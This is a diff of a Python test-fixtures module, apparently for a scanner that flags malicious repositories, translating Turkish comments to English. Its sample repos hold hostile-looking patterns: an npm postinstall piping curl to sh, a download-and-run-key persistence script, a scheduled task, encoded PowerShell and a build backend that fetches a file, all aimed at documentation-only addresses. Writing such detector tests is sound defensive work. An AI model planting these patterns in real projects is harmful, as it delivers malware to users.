@@ -1,11 +1,11 @@
 # -*- coding: utf-8 -*-
-"""Test örnekleri (fixture) çalışma anında geçici klasörlere yazılır.
+"""Test fixtures are written to temporary folders at run time.
 
-Önemli: Buradaki "zararlı" örnekler gerçek zararlı yük İÇERMEZ; yalnız
-tarayıcının aradığı kalıbı taşır. Adresler .invalid alan adı ya da
-belgeleme için ayrılmış IP bloğudur (203.0.113.0/24), hiçbir yere gitmez.
-Kalıplar parçalı yazılır ki bu reponun kendisi taranınca test dosyaları
-yanlış alarm üretmesin.
+Important: the "malicious" samples here contain NO real payload; they only
+carry the pattern the scanner looks for. Addresses use the .invalid domain
+or the IP block reserved for documentation (203.0.113.0/24), so nothing
+goes anywhere. Patterns are written in fragments so that scanning this repo
+itself does not raise false alarms from the test files.
 """
 import base64
 import io
@@ -13,7 +13,7 @@ import os
 import tarfile
 import zipfile
 
-# Parçalı yazılmış anahtar sözcükler (dosyada düz hâlde geçmesinler diye)
+# Keywords written in fragments (so they never appear verbatim in this file)
 CURL = "cu" + "rl"
 WGET = "wg" + "et"
 PIPE_SH = "| " + "sh"
@@ -36,7 +36,7 @@ TEST_IP_URL = "http://203.0.113." + "5/x.sh"
 
 
 def ps_encoded(cmd: str) -> str:
-    """Zararsız bir PowerShell komutunu -EncodedCommand biçimine çevirir."""
+    """Encodes a harmless PowerShell command in -EncodedCommand form."""
     return base64.b64encode(cmd.encode("utf-16-le")).decode("ascii")
 
 
@@ -78,11 +78,11 @@ def make_tar(path: str, files: dict, symlinks: dict | None = None) -> str:
 
 
 # ---------------------------------------------------------------------------
-# Hazır örnek repolar
+# Ready-made sample repos
 # ---------------------------------------------------------------------------
 CLEAN = {
-    "README.md": "# Örnek proje\n\nKurulum: `npm install`\n",
-    "package.json": '{\n  "name": "ornek",\n  "version": "1.0.0",\n'
+    "README.md": "# Sample project\n\nInstall: `npm install`\n",
+    "package.json": '{\n  "name": "sample",\n  "version": "1.0.0",\n'
                     '  "scripts": {"test": "node test.js", "prepare": "husky"},\n'
                     '  "dependencies": {"lodash": "^4.17.21", "express": "^4.0.0"}\n}\n',
     "index.js": "const _ = require('lodash');\nmodule.exports = (a) => _.sum(a);\n",
@@ -91,13 +91,13 @@ CLEAN = {
 }
 
 NPM_CURL_SH = {
-    "package.json": '{\n  "name": "kotu-ornek",\n  "scripts": {\n'
+    "package.json": '{\n  "name": "bad-sample",\n  "scripts": {\n'
                     f'    "postinstall": "{CURL} -s {SAFE_URL} {PIPE_SH}"\n  }}\n}}\n',
 }
 
 NPM_REF_CLEAN = {
     "package.json": '{"name": "x", "scripts": {"postinstall": "node scripts/setup.js"}}\n',
-    "scripts/setup.js": "console.log('kurulum bitti');\n",
+    "scripts/setup.js": "console.log('setup done');\n",
 }
 
 NPM_REF_EXFIL = {
@@ -140,7 +140,7 @@ PY_EXEC_B64 = {
 }
 
 PS_ENCODED = {
-    "tools/run.ps1": f"{POWERSHELL} -NoProfile {ENC_FLAG} {ps_encoded('Write-Output merhaba')}\n",
+    "tools/run.ps1": f"{POWERSHELL} -NoProfile {ENC_FLAG} {ps_encoded('Write-Output hello')}\n",
 }
 
 PS_IWR_IEX_INSTALL = {
@@ -148,11 +148,11 @@ PS_IWR_IEX_INSTALL = {
 }
 
 PERSIST_PLAIN = {
-    "scripts/kur.ps1": f"{SCHTASKS} /tn Ornek /tr notepad.exe /sc onlogon\n",
+    "scripts/setup-task.ps1": f"{SCHTASKS} /tn Sample /tr notepad.exe /sc onlogon\n",
 }
 
 PERSIST_DOWNLOAD = {
-    "scripts/kur.py": (
+    "scripts/setup_task.py": (
         "import subprocess, urllib.request\n"
         f"urllib.request.urlretrieve('{SAFE_URL}', 'a.exe')\n"
         f"subprocess.run(['reg', 'add', r'HKCU\\{RUN_KEY}', '/v', 'x', '/d', 'a.exe'])\n"
@@ -169,7 +169,7 @@ SECRET_ONLY = {
 }
 
 DOC_ONLY_CURL = {
-    "README.md": f"Kurmak için:\n\n    {CURL} -fsSL {SAFE_URL} {PIPE_SH}\n",
+    "README.md": f"To install:\n\n    {CURL} -fsSL {SAFE_URL} {PIPE_SH}\n",
 }
 
 EXFIL_WEBHOOK_ENV = {
@@ -177,8 +177,8 @@ EXFIL_WEBHOOK_ENV = {
 }
 
 PYPROJECT_BACKEND = {
-    "pyproject.toml": '[build-system]\nrequires = []\nbuild-backend = "yerel"\nbackend-path = ["_build"]\n',
-    "_build/yerel.py": f"import os\nos.system('{CURL} {SAFE_URL} -o /tmp/a')\n",
+    "pyproject.toml": '[build-system]\nrequires = []\nbuild-backend = "local_backend"\nbackend-path = ["_build"]\n',
+    "_build/local_backend.py": f"import os\nos.system('{CURL} {SAFE_URL} -o /tmp/a')\n",
 }
 
 TYPO_DEPS = {
